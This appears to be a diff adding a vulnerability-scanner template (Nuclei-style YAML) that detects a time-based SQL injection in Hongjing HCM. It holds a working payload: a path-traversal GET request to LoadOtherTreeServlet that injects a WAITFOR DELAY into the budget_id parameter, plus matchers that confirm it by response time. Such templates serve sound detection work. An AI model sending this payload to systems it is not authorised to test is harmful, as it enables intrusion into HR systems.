@@ -1,0 +1,29 @@
+id: hjsoft-hcm-tb-sqli
+info:
+  name: Hongjing HCM - Time-Based Sql Injection
+  severity: high
+  tags:
+  - time-based-sqli
+  - sqli
+  - hjsoft
+  - management-system
+  - vuln
+requests:
+- raw:
+  - '@timeout: 20s
+
+    GET /w_selfservice/oauthservlet/%2e./.%2e/gz/LoadOtherTreeServlet?modelflag=4&budget_id=1%29%3BWAITFOR+DELAY+%270%3A0%3A6%27--&flag=1
+    HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - duration>=6
+    - contains_all(body,"TreeNode","tab_id")
+    - contains(header,"text/xml")
+    - status_code == 200
+    condition: and
